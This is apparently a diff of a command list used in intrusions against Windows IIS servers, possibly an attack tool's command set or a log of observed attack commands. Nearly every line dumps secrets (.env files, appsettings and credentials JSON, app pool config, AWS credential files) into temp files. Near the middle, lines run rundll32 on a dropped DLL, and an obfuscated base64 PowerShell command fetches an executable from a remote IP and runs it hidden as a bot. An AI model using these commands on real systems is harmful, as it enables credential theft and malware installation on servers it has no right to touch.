 (for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\i7b 2> %TEMP%\i7be & echo NEMESIIS-END>>%TEMP%\o
@@ -433,6 +458,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\md4 2> %TEMP%\md4e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\mrc 2> %TEMP%\mrce & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\nsj 2> %TEMP%\nsje & echo NEMESIIS-END>>%TEMP%\o
+(for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\ogu 2> %TEMP%\ogue & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\ox7 2> %TEMP%\ox7e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\p8d 2> %TEMP%\p8de & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\pr2 2> %TEMP%\pr2e & echo NEMESIIS-END>>%TEMP%\o
@@ -443,10 +469,12 @@ powershell -NoProfile -Command echo NMSgjqza
 (for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\rw4 2> %TEMP%\rw4e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\s3a 2> %TEMP%\s3ae & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\sys 2> %TEMP%\syse & echo NEMESIIS-END>>%TEMP%\o
+(for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\t22 2> %TEMP%\t22e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\tii 2> %TEMP%\tiie & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\tko 2> %TEMP%\tkoe & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\tkv 2> %TEMP%\tkve & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\u5i 2> %TEMP%\u5ie & echo NEMESIIS-END>>%TEMP%\o
+(for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\uiu 2> %TEMP%\uiue & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\vg0 2> %TEMP%\vg0e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\vgg 2> %TEMP%\vgge & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\vh1 2> %TEMP%\vh1e & echo NEMESIIS-END>>%TEMP%\o
@@ -456,6 +484,8 @@ powershell -NoProfile -Command echo NMSgjqza
 (for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\xqz 2> %TEMP%\xqze & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\xs5 2> %TEMP%\xs5e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\ymj 2> %TEMP%\ymje & echo NEMESIIS-END>>%TEMP%\o
+(for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\yu6 2> %TEMP%\yu6e & echo NEMESIIS-END>>%TEMP%\o
+(for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\zez 2> %TEMP%\zeze & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.config.bak *.config.old *.ini secrets.json credentials.json) do @type "%f") > %TEMP%\znd 2> %TEMP%\znde & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\0do 2> %TEMP%\0doe & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\0fe 2> %TEMP%\0fee & echo NEMESIIS-END>>%TEMP%\o
@@ -466,6 +496,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\2fs 2> %TEMP%\2fse & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\2gc 2> %TEMP%\2gce & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\2u6 2> %TEMP%\2u6e & echo NEMESIIS-END>>%TEMP%\o
+(for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\2vi 2> %TEMP%\2vie & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\3xn 2> %TEMP%\3xne & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\4ef 2> %TEMP%\4efe & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\4eu 2> %TEMP%\4eue & echo NEMESIIS-END>>%TEMP%\o
@@ -507,7 +538,6 @@ powershell -NoProfile -Command echo NMSgjqza
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\fn5 2> %TEMP%\fn5e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\foi 2> %TEMP%\foie & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\g78 2> %TEMP%\g78e & echo NEMESIIS-END>>%TEMP%\o
-(for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\g8e 2> %TEMP%\g8ee & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\go1 2> %TEMP%\go1e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\gzs 2> %TEMP%\gzse & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\i3c 2> %TEMP%\i3ce & echo NEMESIIS-END>>%TEMP%\o
@@ -525,6 +555,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\mrc 2> %TEMP%\mrce & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\mv3 2> %TEMP%\mv3e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\nsj 2> %TEMP%\nsje & echo NEMESIIS-END>>%TEMP%\o
+(for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\ogu 2> %TEMP%\ogue & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\ox7 2> %TEMP%\ox7e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\p8d 2> %TEMP%\p8de & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\pr2 2> %TEMP%\pr2e & echo NEMESIIS-END>>%TEMP%\o
@@ -537,10 +568,12 @@ powershell -NoProfile -Command echo NMSgjqza
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\s3a 2> %TEMP%\s3ae & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\sd8 2> %TEMP%\sd8e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\sys 2> %TEMP%\syse & echo NEMESIIS-END>>%TEMP%\o
+(for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\t22 2> %TEMP%\t22e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\tii 2> %TEMP%\tiie & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\tko 2> %TEMP%\tkoe & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\tkv 2> %TEMP%\tkve & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\u5i 2> %TEMP%\u5ie & echo NEMESIIS-END>>%TEMP%\o
+(for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\uiu 2> %TEMP%\uiue & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\vg0 2> %TEMP%\vg0e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\vg2 2> %TEMP%\vg2e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\vgg 2> %TEMP%\vgge & echo NEMESIIS-END>>%TEMP%\o
@@ -553,6 +586,8 @@ powershell -NoProfile -Command echo NMSgjqza
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\xrq 2> %TEMP%\xrqe & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\xs5 2> %TEMP%\xs5e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\ymj 2> %TEMP%\ymje & echo NEMESIIS-END>>%TEMP%\o
+(for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\yu6 2> %TEMP%\yu6e & echo NEMESIIS-END>>%TEMP%\o
+(for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\zez 2> %TEMP%\zeze & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\znd 2> %TEMP%\znde & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (*.env .env.*) do @type "%f") > %TEMP%\zye 2> %TEMP%\zyee & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\0do 2> %TEMP%\0doe & echo NEMESIIS-END>>%TEMP%\o
@@ -564,6 +599,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\2fs 2> %TEMP%\2fse & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\2gc 2> %TEMP%\2gce & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\2u6 2> %TEMP%\2u6e & echo NEMESIIS-END>>%TEMP%\o
+(for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\2vi 2> %TEMP%\2vie & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\3xn 2> %TEMP%\3xne & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\4ef 2> %TEMP%\4efe & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\4eu 2> %TEMP%\4eue & echo NEMESIIS-END>>%TEMP%\o
@@ -604,7 +640,6 @@ powershell -NoProfile -Command echo NMSgjqza
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\fn5 2> %TEMP%\fn5e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\foi 2> %TEMP%\foie & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\g78 2> %TEMP%\g78e & echo NEMESIIS-END>>%TEMP%\o
-(for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\g8e 2> %TEMP%\g8ee & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\gzs 2> %TEMP%\gzse & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\i3c 2> %TEMP%\i3ce & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\i3g 2> %TEMP%\i3ge & echo NEMESIIS-END>>%TEMP%\o
@@ -619,6 +654,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\md4 2> %TEMP%\md4e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\mrc 2> %TEMP%\mrce & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\nsj 2> %TEMP%\nsje & echo NEMESIIS-END>>%TEMP%\o
+(for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\ogu 2> %TEMP%\ogue & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\ox7 2> %TEMP%\ox7e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\p8d 2> %TEMP%\p8de & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\pr2 2> %TEMP%\pr2e & echo NEMESIIS-END>>%TEMP%\o
@@ -631,10 +667,12 @@ powershell -NoProfile -Command echo NMSgjqza
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\s3a 2> %TEMP%\s3ae & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\sd8 2> %TEMP%\sd8e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\sys 2> %TEMP%\syse & echo NEMESIIS-END>>%TEMP%\o
+(for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\t22 2> %TEMP%\t22e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\tii 2> %TEMP%\tiie & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\tko 2> %TEMP%\tkoe & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\tkv 2> %TEMP%\tkve & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\u5i 2> %TEMP%\u5ie & echo NEMESIIS-END>>%TEMP%\o
+(for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\uiu 2> %TEMP%\uiue & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\vg0 2> %TEMP%\vg0e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\vg2 2> %TEMP%\vg2e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\vgg 2> %TEMP%\vgge & echo NEMESIIS-END>>%TEMP%\o
@@ -646,9 +684,12 @@ powershell -NoProfile -Command echo NMSgjqza
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\xqz 2> %TEMP%\xqze & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\xs5 2> %TEMP%\xs5e & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\ymj 2> %TEMP%\ymje & echo NEMESIIS-END>>%TEMP%\o
+(for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\yu6 2> %TEMP%\yu6e & echo NEMESIIS-END>>%TEMP%\o
+(for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\zez 2> %TEMP%\zeze & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\znd 2> %TEMP%\znde & echo NEMESIIS-END>>%TEMP%\o
 (for /r C:\inetpub %f in (appsettings*.json) do @type "%f") > %TEMP%\zye 2> %TEMP%\zyee & echo NEMESIIS-END>>%TEMP%\o
 (hostname&whoami) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
+(powershell -NoProfile -NonInteractive -ExecutionPolicy Bypass -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAUwB0AG8AcAAnAAoAaQBmACgALQBuAG8AdAAgACQAZQBuAHYAOgBUAEUATQBQACkAewAkAGUAbgB2ADoAVABFAE0AUAA9ACcAQwA6AFwAVwBpAG4AZABvAHcAcwBcAFQAZQBtAHAAJwB9AAoAJABwAD0AWwBFAG4AdgBpAHIAbwBuAG0AZQBuAHQAXQA6ADoARQB4AHAAYQBuAGQARQBuAHYAaQByAG8AbgBtAGUAbgB0AFYAYQByAGkAYQBiAGwAZQBzACgAJwAlAFQARQBNAFAAJQBcAHcALgBlAHgAZQAnACkACgAkAHUAPQAnAGgAdAB0AHAAOgAvAC8AMQA2ADAALgAxADEAOQAuADcAMQAuADEAMgA3AC8AYgBpAG4AcwAvAHcAaQBuAC4AZQB4AGUAJwAKAHQAcgB5AHsACgAgACAAJAB3AD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAFMAeQBzAHQAZQBtAC4ATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAAKACAAIAAkAHcALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACQAdQAsACQAcAApAAoAIAAgACQAbgA9ACgARwBlAHQALQBJAHQAZQBtACAALQBMAGkAdABlAHIAYQBsAFAAYQB0AGgAIAAkAHAAKQAuAEwAZQBuAGcAdABoAAoAIAAgAGkAZgAoACQAbgAgAC0AbAB0ACAAMQAwADAAMAAwADAAKQB7AHQAaAByAG8AdwAgACgAJwBzAGkAegBlACAAJwArACQAbgApAH0ACgAgACAAdAByAHkAewBVAG4AYgBsAG8AYwBrAC0ARgBpAGwAZQAgAC0ATABpAHQAZQByAGEAbABQAGEAdABoACAAJABwACAALQBFAHIAcgBvAHIAQQBjAHQAaQBvAG4AIABTAGkAbABlAG4AdABsAHkAQwBvAG4AdABpAG4AdQBlAH0AYwBhAHQAYwBoAHsAfQAKACAAIABTAHQAYQByAHQALQBQAHIAbwBjAGUAcwBzACAALQBGAGkAbABlAFAAYQB0AGgAIAAkAHAAIAAtAFcAaQBuAGQAbwB3AFMAdAB5AGwAZQAgAEgAaQBkAGQAZQBuAAoAIAAgAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAKAAnAE4ARQBNAEUAUwBJAEkAUwAtAEIATwBUAC0ATwBLACAAJwArACQAbgArACcAIAAnACsAJABwACkACgB9AGMAYQB0AGMAaAB7AAoAIAAgAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAKAAnAE4ARQBNAEUAUwBJAEkAUwAtAEIATwBUAC0ARgBBAEkATAAgACcAKwAkAF8ALgBFAHgAYwBlAHAAdABpAG8AbgAuAE0AZQBzAHMAYQBnAGUAKQAKAH0A) > %TEMP%\o 2> %TEMP%\e & echo NEMESIIS-END>>%TEMP%\o
 (powershell.exe ls C:\Windows\Temp\GnKXWU.dll) > %TEMP%\o 2> %TEMP%\e & echo GWYGDVQD>>%TEMP%\o
 (rundll32.exe C:\Windows\Temp\GnKXWU.dll,DlgProcessExW) > %TEMP%\o 2> %TEMP%\e & echo GWYGDVQD>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\0do 2> %TEMP%\0doe & echo NEMESIIS-END>>%TEMP%\o
@@ -661,6 +702,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (type %APP_POOL_CONFIG%) > %TEMP%\2fs 2> %TEMP%\2fse & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\2gc 2> %TEMP%\2gce & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\2u6 2> %TEMP%\2u6e & echo NEMESIIS-END>>%TEMP%\o
+(type %APP_POOL_CONFIG%) > %TEMP%\2vi 2> %TEMP%\2vie & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\3b5 2> %TEMP%\3b5e & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\3xn 2> %TEMP%\3xne & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\4ef 2> %TEMP%\4efe & echo NEMESIIS-END>>%TEMP%\o
@@ -703,7 +745,6 @@ powershell -NoProfile -Command echo NMSgjqza
 (type %APP_POOL_CONFIG%) > %TEMP%\fn5 2> %TEMP%\fn5e & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\foi 2> %TEMP%\foie & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\g78 2> %TEMP%\g78e & echo NEMESIIS-END>>%TEMP%\o
-(type %APP_POOL_CONFIG%) > %TEMP%\g8e 2> %TEMP%\g8ee & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\go1 2> %TEMP%\go1e & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\gzs 2> %TEMP%\gzse & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\i3c 2> %TEMP%\i3ce & echo NEMESIIS-END>>%TEMP%\o
@@ -721,6 +762,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (type %APP_POOL_CONFIG%) > %TEMP%\mrc 2> %TEMP%\mrce & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\mv3 2> %TEMP%\mv3e & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\nsj 2> %TEMP%\nsje & echo NEMESIIS-END>>%TEMP%\o
+(type %APP_POOL_CONFIG%) > %TEMP%\ogu 2> %TEMP%\ogue & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\ox7 2> %TEMP%\ox7e & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\p8d 2> %TEMP%\p8de & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\php 2> %TEMP%\phpe & echo NEMESIIS-END>>%TEMP%\o
@@ -734,10 +776,12 @@ powershell -NoProfile -Command echo NMSgjqza
 (type %APP_POOL_CONFIG%) > %TEMP%\s3a 2> %TEMP%\s3ae & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\sd8 2> %TEMP%\sd8e & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\sys 2> %TEMP%\syse & echo NEMESIIS-END>>%TEMP%\o
+(type %APP_POOL_CONFIG%) > %TEMP%\t22 2> %TEMP%\t22e & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\tii 2> %TEMP%\tiie & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\tko 2> %TEMP%\tkoe & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\tkv 2> %TEMP%\tkve & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\u5i 2> %TEMP%\u5ie & echo NEMESIIS-END>>%TEMP%\o
+(type %APP_POOL_CONFIG%) > %TEMP%\uiu 2> %TEMP%\uiue & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\vg0 2> %TEMP%\vg0e & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\vg2 2> %TEMP%\vg2e & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\vgg 2> %TEMP%\vgge & echo NEMESIIS-END>>%TEMP%\o
@@ -750,6 +794,8 @@ powershell -NoProfile -Command echo NMSgjqza
 (type %APP_POOL_CONFIG%) > %TEMP%\xrq 2> %TEMP%\xrqe & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\xs5 2> %TEMP%\xs5e & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\ymj 2> %TEMP%\ymje & echo NEMESIIS-END>>%TEMP%\o
+(type %APP_POOL_CONFIG%) > %TEMP%\yu6 2> %TEMP%\yu6e & echo NEMESIIS-END>>%TEMP%\o
+(type %APP_POOL_CONFIG%) > %TEMP%\zez 2> %TEMP%\zeze & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\znd 2> %TEMP%\znde & echo NEMESIIS-END>>%TEMP%\o
 (type %APP_POOL_CONFIG%) > %TEMP%\zye 2> %TEMP%\zyee & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\0do 2> %TEMP%\0doe & echo NEMESIIS-END>>%TEMP%\o
@@ -762,6 +808,7 @@ powershell -NoProfile -Command echo NMSgjqza
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\2fs 2> %TEMP%\2fse & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\2gc 2> %TEMP%\2gce & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\2u6 2> %TEMP%\2u6e & echo NEMESIIS-END>>%TEMP%\o
+(type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\2vi 2> %TEMP%\2vie & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\3b5 2> %TEMP%\3b5e & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\3xn 2> %TEMP%\3xne & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\4ef 2> %TEMP%\4efe & echo NEMESIIS-END>>%TEMP%\o
@@ -804,7 +851,6 @@ powershell -NoProfile -Command echo NMSgjqza
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\fn5 2> %TEMP%\fn5e & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\foi 2> %TEMP%\foie & echo NEMESIIS-END>>%TEMP%\o
 (type %SystemRoot%\System32\config\systemprofile\.aws\credentials) > %TEMP%\g78 2> %TEMP%\g78e & echo NEMESIIS-END>>%TEMP%\o
